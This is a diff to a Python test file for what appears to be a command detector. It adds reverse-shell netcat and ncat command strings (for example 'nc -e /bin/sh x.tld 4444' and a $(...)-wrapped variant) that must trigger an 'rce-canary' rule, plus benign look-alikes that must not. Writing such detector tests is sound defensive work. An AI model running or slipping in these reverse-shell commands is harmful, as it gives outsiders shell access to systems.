@@ -1697,7 +1697,12 @@ class TestT15GapFills(unittest.TestCase):
                     "ncat --sh-exec 'bash -i' x.tld 4444",
                     "ncat --exec /bin/bash x.tld 4444",
                     "nc.exe x.tld 4444 -e cmd.exe",
-                    "cd /tmp && nc x.tld 4444 -e python3"):
+                    "cd /tmp && nc x.tld 4444 -e python3",
+                    "nc.traditional -e /bin/sh x.tld 4444",
+                    "C:\\tools\\nc.exe -e cmd.exe x.tld 4444",
+                    'nc -e "/bin/sh" x.tld 4444',
+                    "ncat --exec=/bin/bash x.tld 4444",
+                    "$(nc -e /bin/sh x.tld 4444)"):
             self.assertIn("rce-canary", self._ids(cmd), msg=cmd)
 
     def test_ordinary_netcat_not_blocked(self):
@@ -1710,7 +1715,9 @@ class TestT15GapFills(unittest.TestCase):
                     "ncat --ssl api.x.tld 443",
                     "ncat -C mail.x.tld 25",
                     "grep -e bash nc.log",
-                    "ncdu -e sh"):
+                    "ncdu -e sh",
+                    "nc -e shell.x.tld 80",
+                    "nc -c shellcheck.x.tld 80"):
             self.assertNotIn("rce-canary", self._ids(cmd), msg=cmd)
 
     def test_legit_data_piping_not_blocked(self):
